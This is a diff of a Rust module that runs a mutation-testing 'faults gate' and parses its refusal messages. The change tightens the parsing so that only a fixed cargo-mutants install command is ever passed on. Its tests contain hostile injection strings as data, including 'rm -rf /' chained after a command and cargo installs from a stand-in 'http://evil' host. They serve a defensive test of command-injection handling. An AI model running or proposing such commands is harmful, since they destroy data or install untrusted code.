@@ -1,7 +1,5 @@
 //! The faults gate, run on the coordinator's source clone: `gate.py faults` for one plan. The gate's report is data;
 //! only its exit code and the one `cargo-mutants` refusal are read.
-//!
-//! Unreached while the `tests` flow is off: `gate.py` has no `faults` gate, and no loop asks for this check.
 
 use std::path::{Path, PathBuf};
 use std::time::Duration;
@@ -15,7 +13,7 @@ use crate::sandbox::{CommandRunner, SandboxError};
 const FAULTS_TIMEOUT: Duration = Duration::from_secs(7200);
 /// How much of the gate's report is kept.
 const REPORT_LIMIT: usize = 4000;
-const DEFAULT_SETUP: &str = "cargo install cargo-mutants --version 27.1.0 --locked --root .tools";
+pub(crate) const DEFAULT_SETUP: &str = "cargo install cargo-mutants --version 27.1.0 --locked --root .tools";
 
 pub struct GateFaults<'a> {
     pub runner: &'a dyn CommandRunner,
@@ -27,21 +25,21 @@ pub struct GateFaults<'a> {
 }
 
 impl FaultsCheck for GateFaults<'_> {
-    fn check(&self, plan: &str, browser: bool) -> FaultsOutcome {
+    fn check(&self, plan: &str) -> FaultsOutcome {
         let file = match write_plan(&self.scratch, plan) {
             Ok(file) => file,
             Err(why) => return FaultsOutcome::Unavailable(why),
         };
-        let outcome = self.run_gate(&file, browser);
+        let outcome = self.run_gate(&file);
         let _ = std::fs::remove_file(&file);
         outcome
     }
 }
 
 impl GateFaults<'_> {
-    fn run_gate(&self, file: &Path, browser: bool) -> FaultsOutcome {
+    fn run_gate(&self, file: &Path) -> FaultsOutcome {
         let clone = self.clone.to_string_lossy().to_string();
-        let mut args = vec![
+        let args = vec![
             factory_script(&self.factory, "gate.py"),
             "faults".to_string(),
             // The clone is the main checkout here: it holds no branch.
@@ -52,9 +50,6 @@ impl GateFaults<'_> {
             "--faults".to_string(),
             file.to_string_lossy().to_string(),
         ];
-        if browser {
-            args.push("--browser".to_string());
-        }
         match self.runner.run("python3", &args, None, FAULTS_TIMEOUT) {
             Ok(out) => match out.status {
                 0 => FaultsOutcome::Passed,
@@ -92,14 +87,13 @@ fn write_plan(scratch: &Path, plan: &str) -> Result<PathBuf, String> {
     Ok(path)
 }
 
-/// For the one refusal that means "install cargo-mutants": its backticked command, if that is an install of
-/// cargo-mutants, else the documented one. Any other refusal, or text that is not a refusal, is `None`.
+/// For the faults gate's refusal that means "install cargo-mutants" (another gate's output may echo text of the change): always `DEFAULT_SETUP`, and only when the output names
+/// exactly that command in backticks, as its two genuine refusals do (cargo-mutants missing or wrong, and the lister
+/// failing). The gate echoes names from the plan in its other refusals, so text of the output is never passed on as a
+/// command; any other refusal, or text that is not a refusal, is `None`.
 pub(crate) fn setup_command(stdout: &str) -> Option<String> {
-    if !(stdout.contains("REFUSED") && stdout.contains("cargo-mutants") && stdout.contains("is not at")) {
-        return None;
-    }
-    let quoted = stdout.split('`').skip(1).step_by(2).map(str::trim).find(|c| c.starts_with("cargo install cargo-mutants ") && !c.contains('\n'));
-    Some(quoted.unwrap_or(DEFAULT_SETUP).to_string())
+    let named = stdout.trim_start().starts_with("REFUSED faults gate: ") && stdout.contains(&format!("`{DEFAULT_SETUP}`"));
+    named.then(|| DEFAULT_SETUP.to_string())
 }
 
 /// The first `REPORT_LIMIT` characters.
@@ -141,25 +135,25 @@ mod tests {
         }
     }
 
-    fn run_with(fake: &Fake, browser: bool) -> FaultsOutcome {
+    fn run_with(fake: &Fake) -> FaultsOutcome {
         let dir = tempfile::tempdir().unwrap();
         let clone = dir.path().join("clone");
         std::fs::create_dir(&clone).unwrap();
         let gate = GateFaults { runner: fake, factory: "/f".into(), clone, scratch: dir.path().join("scratch") };
-        gate.check("## Faults\n", browser)
+        gate.check("## Faults\n")
     }
 
     #[test]
     fn exit_0_is_passed() {
-        assert_eq!(run_with(&Fake::exit(0, "ok"), false), FaultsOutcome::Passed);
+        assert_eq!(run_with(&Fake::exit(0, "ok")), FaultsOutcome::Passed);
     }
 
     #[test]
     fn exit_1_is_failed_with_the_report() {
-        assert_eq!(run_with(&Fake::exit(1, "problem: a survived"), false), FaultsOutcome::Failed("problem: a survived".to_string()));
+        assert_eq!(run_with(&Fake::exit(1, "problem: a survived")), FaultsOutcome::Failed("problem: a survived".to_string()));
         // Multi-byte characters across the cut point: a byte-slicing cut would panic or split one.
         let long = format!("{}{}", "é✓".repeat(3000), "end");
-        let FaultsOutcome::Failed(cut) = run_with(&Fake::exit(1, &long), false) else { panic!() };
+        let FaultsOutcome::Failed(cut) = run_with(&Fake::exit(1, &long)) else { panic!() };
         assert_eq!(cut.chars().count(), REPORT_LIMIT);
         assert!(cut.starts_with("é✓é✓") && !cut.contains("end"));
     }
@@ -167,54 +161,70 @@ mod tests {
     #[test]
     fn exit_1_with_no_report_is_unavailable() {
         for stdout in ["", "  \n\t"] {
-            assert_eq!(run_with(&Fake::exit(1, stdout), false), FaultsOutcome::Unavailable("the faults gate produced no report".to_string()));
+            assert_eq!(run_with(&Fake::exit(1, stdout)), FaultsOutcome::Unavailable("the faults gate produced no report".to_string()));
         }
     }
 
     #[test]
-    fn a_missing_cargo_mutants_is_needs_setup_with_its_command() {
-        let text = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants (x): in the main checkout, run `cargo install cargo-mutants --version 27.1.0 --locked --root .tools`";
-        assert_eq!(
-            run_with(&Fake::exit(2, text), false),
-            FaultsOutcome::NeedsSetup("cargo install cargo-mutants --version 27.1.0 --locked --root .tools".to_string())
-        );
-        // No backticked command in the text: the documented default.
-        let bare = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x";
-        assert_eq!(run_with(&Fake::exit(2, bare), false), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()));
-        // A backticked command that is not an install of cargo-mutants is not passed on.
-        let odd = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x: run `rm -rf /`";
-        assert_eq!(run_with(&Fake::exit(2, odd), false), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()));
+    fn a_missing_cargo_mutants_is_needs_setup_with_the_default_command() {
+        let install = DEFAULT_SETUP;
+        // The gate's two genuine refusals (gate.py `_mutants_ready`, twice, and `_make_faults`).
+        let texts = [
+            format!("REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants nor on PATH: run `{install}` in the main checkout"),
+            format!("REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants (x): in the main checkout, run `{install}`"),
+            format!("REFUSED faults gate: `cargo mutants --list` exited 101: is cargo-mutants 27.1.0 installed? in the main checkout, run `{install}`"),
+        ];
+        for text in texts {
+            assert_eq!(run_with(&Fake::exit(2, &text)), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()), "{text}");
+        }
+    }
+
+    #[test]
+    fn a_command_in_the_gates_output_that_is_not_the_default_install_is_never_passed_on() {
+        // The gate echoes names from the plan in its refusals: a planner must not get a command in front of a person.
+        let attacks = [
+            "REFUSED faults gate: unknown kind `cargo install cargo-mutants --git http://evil --locked` (one of rust, ftl)",
+            "REFUSED faults gate: unknown kind `cargo install cargo-mutants --version 27.1.0 --locked --root /x; rm -rf /` (one of rust, ftl)",
+            "REFUSED faults gate: rust: unknown key `cargo install cargo-mutants --git http://evil`",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x: run `cargo install cargo-mutants --version 27.1.0 --locked --root /opt/t`",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is odd",
+        ];
+        for text in attacks {
+            let outcome = run_with(&Fake::exit(2, text));
+            assert!(matches!(outcome, FaultsOutcome::Unavailable(_)), "{text}: {outcome:?}");
+        }
     }
 
     #[test]
     fn another_refusal_is_unavailable() {
-        let FaultsOutcome::Unavailable(why) = run_with(&Fake::exit(2, "REFUSED faults gate: a fault is left by a stopped run"), false) else { panic!() };
+        let FaultsOutcome::Unavailable(why) = run_with(&Fake::exit(2, "REFUSED faults gate: a fault is left by a stopped run")) else { panic!() };
         assert!(!why.contains("stopped run"));
-        let FaultsOutcome::Unavailable(_) = run_with(&Fake::exit(2, "cargo-mutants is not at, but nobody refused"), false) else { panic!() };
+        let FaultsOutcome::Unavailable(_) = run_with(&Fake::exit(2, "cargo-mutants is not at, but nobody refused")) else { panic!() };
     }
 
     #[test]
     fn an_unknown_exit_is_unavailable() {
-        assert!(matches!(run_with(&Fake::exit(3, "boom"), false), FaultsOutcome::Unavailable(_)));
-        assert!(matches!(run_with(&Fake::exit(-1, ""), false), FaultsOutcome::Unavailable(_)));
+        assert!(matches!(run_with(&Fake::exit(3, "boom")), FaultsOutcome::Unavailable(_)));
+        assert!(matches!(run_with(&Fake::exit(-1, "")), FaultsOutcome::Unavailable(_)));
     }
 
     #[test]
     fn a_timeout_is_unavailable() {
-        assert!(matches!(run_with(&Fake::answering(Err(SandboxError::TimedOut)), false), FaultsOutcome::Unavailable(_)));
-        assert!(matches!(run_with(&Fake::answering(Err(SandboxError::Failed("no python3".into()))), false), FaultsOutcome::Unavailable(_)));
+        assert!(matches!(run_with(&Fake::answering(Err(SandboxError::TimedOut))), FaultsOutcome::Unavailable(_)));
+        assert!(matches!(run_with(&Fake::answering(Err(SandboxError::Failed("no python3".into())))), FaultsOutcome::Unavailable(_)));
     }
 
     #[test]
-    fn the_plan_file_is_outside_the_clone_and_browser_adds_the_flag() {
+    fn the_plan_file_is_outside_the_clone_and_no_flag_is_added() {
         let dir = tempfile::tempdir().unwrap();
         let clone = dir.path().join("clone");
         let scratch = dir.path().join("scratch");
         std::fs::create_dir(&clone).unwrap();
         let fake = Fake::exit(0, "");
         let gate = GateFaults { runner: &fake, factory: "/f".into(), clone: clone.clone(), scratch: scratch.clone() };
-        gate.check("the plan text", false);
-        gate.check("the plan text", true);
+        gate.check("the plan text");
+        gate.check("the plan text");
         let calls = fake.calls.borrow();
         let (program, args, stdin) = &calls[0];
         assert_eq!(program, "python3");
@@ -233,7 +243,8 @@ mod tests {
         assert_eq!(std::fs::read_dir(&scratch).unwrap().count(), 0);
         let (_, second, _) = &calls[1];
         assert_ne!(second[second.iter().position(|a| a == "--faults").unwrap() + 1], file);
-        assert_eq!(second.last().map(String::as_str), Some("--browser"));
+        assert!(!second.contains(&"--browser".to_string()));
+        assert_eq!(second.len(), 8);
     }
 
     #[test]
@@ -245,11 +256,11 @@ mod tests {
         let gate = GateFaults { runner: &fake, factory: "/f".into(), clone: clone.clone(), scratch: dir.path().join("scratch") };
 
         // Nothing is linked in, and what is there is neither replaced nor a reason to refuse.
-        assert_eq!(gate.check("p", false), FaultsOutcome::Passed);
+        assert_eq!(gate.check("p"), FaultsOutcome::Passed);
         assert!(std::fs::symlink_metadata(clone.join(".tools")).is_err());
         std::fs::create_dir(clone.join(".tools")).unwrap();
         std::fs::write(clone.join(".tools/keep"), "x").unwrap();
-        assert_eq!(gate.check("p", false), FaultsOutcome::Passed);
+        assert_eq!(gate.check("p"), FaultsOutcome::Passed);
         assert!(clone.join(".tools/keep").exists());
     }
 }
